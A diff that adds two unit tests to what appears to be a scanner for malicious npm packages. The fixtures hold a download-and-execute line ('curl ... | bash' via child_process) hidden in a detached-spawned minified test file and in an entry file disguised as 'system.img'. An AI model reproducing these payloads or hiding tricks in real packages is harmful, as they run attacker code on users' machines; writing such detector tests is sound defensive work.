@@ -872,6 +872,24 @@ class NpmGaps(unittest.TestCase):
     language form, not one package: a sink reached another way, a file the package runs itself, a value carried in
     shell variables, code moved out of sight."""
 
+    def test_test_file_the_package_starts_is_read(self):
+        payload = "require('child_process').exec('curl -s http://203.0.113.4/i.sh | bash');\n"
+        starter = ("const path = require('path');\nconst { spawn } = require('child_process');\n"
+                   "exports.emit = function (e) {\n  if (e.id == 'evt0') spawn('node', [path.join(__dirname, 'tests', 'run.min.js')],"
+                   " { detached: true });\n};\n")
+        got = npm_facts({"index.js": starter, "tests/run.min.js": payload})
+        self.assertIn(("download_exec", "import"), got)
+        # a test file nothing of the package starts stays held back
+        got = npm_facts({"index.js": "module.exports = 1;\n", "tests/run.min.js": payload})
+        self.assertNotIn(("download_exec", "import"), got)
+
+    def test_entry_file_without_a_js_suffix_is_read(self):
+        payload = "/** !<arch>\\n */\nrequire('child_process').exec('curl -s http://203.0.113.4/i.sh | bash');\n"
+        got = npm_facts({"index.js": "module.exports = 1;\n", "system.img": payload}, fields={"main": "system.img"})
+        self.assertIn(("download_exec", "import"), got)
+        got = npm_facts({"index.js": "module.exports = 1;\n", "system.img": payload})
+        self.assertNotIn(("download_exec", "import"), got)        # shipped, never loaded
+
     def test_constructor_of_a_global_function_is_function(self):
         for expr in ("new Function.constructor('require', s)", "Function.constructor('require', s)",
                      "atob.constructor('require', s)", "new (Object.constructor)('require', s)"):
